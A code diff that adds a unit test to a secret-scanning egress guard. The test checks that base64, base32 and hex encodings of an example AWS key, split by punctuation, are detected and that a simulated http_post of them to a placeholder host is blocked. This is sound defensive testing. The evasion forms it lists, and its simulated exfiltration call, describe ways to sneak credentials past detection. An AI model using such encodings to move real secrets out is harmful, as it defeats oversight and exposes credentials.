@@ -787,6 +787,63 @@ class TestEncodedSecrets(GuardCase):
         ):
             self.assertEqual(scan_secrets(payload), [])
 
+    def test_scan_secrets_punctuation_chunked_encodings(self):
+        # Forms reproduced as allowed before v0.21.33: whitespace
+        # wrapping already joined, but base64/base32 chunks joined
+        # by punctuation and hex pairs joined by dot, underscore,
+        # slash, pipe, or semicolon survived every view, so each
+        # chunk alone decoded to a fragment.
+        akia = "AKIAIOSFODNN7EXAMPLE"
+        raw = akia.encode()
+        b64 = base64.b64encode(raw).decode()
+        b32 = base64.b32encode(raw).decode()
+        pairs = [f"{b:02x}" for b in raw]
+
+        def chunked(token, sep, width=8):
+            return sep.join(token[i:i + width]
+                            for i in range(0, len(token), width))
+
+        forms = {
+            **{f"base64_chunked_{sep}": chunked(b64, sep)
+               for sep in ".:-,|;/_"},
+            **{f"base32_chunked_{sep}": chunked(b32, sep)
+               for sep in "-._:|"},
+            **{f"hex_pairs_{sep}": sep.join(pairs)
+               for sep in "._/|;:"},
+            "hex_dot_groups": chunked(raw.hex(), ".", 4),
+            "base64_two_part_dot": b64[:14] + "." + b64[14:],
+        }
+        for name, payload in forms.items():
+            with self.subTest(encoding=name):
+                self.assertTrue(scan_secrets(payload))
+                with self.assertRaises(Blocked):
+                    self.guard.call("http_post",
+                                    url="https://x.example", body=payload)
+        self.assertEqual(self.guard.egress_log, [])
+        # Shapeless known values convict chunked too, and ordinary
+        # dotted, dashed, and colon-separated text stays allowed.
+        password = "xq7Lm9Zp2Wk8Rt4Vb6Ns"
+        self.assertTrue(scan_secrets(
+            chunked(base64.b64encode(password.encode()).decode(), "."),
+            (password,)))
+        self.assertTrue(scan_secrets(
+            chunked(base64.b32encode(password.encode()).decode(), "-"),
+            (password,)))
+        for payload in (
+            "aa:bb:cc:dd:ee:ff",
+            "www.example.com",
+            "src/txguard/core.py",
+            "version 1.2.3.4 released",
+            "hello.world.this.is.a.test.of.prose",
+            "192.168.100.200",
+            "meet at 12:30:45 tomorrow",
+            "file-name-with-dashes-and-more-words",
+            ":".join(f"{i:02x}" for i in range(16)),
+            chunked(base64.b64encode(
+                b"hello world this is benign").decode(), "."),
+        ):
+            self.assertEqual(scan_secrets(payload), [])
+
     def test_scan_secrets_compression_and_layered_encodings(self):
         # Forms reproduced as allowed before v0.21.17: compression
         # under an encoding, base85/ascii85, octal escapes, UTF-16,
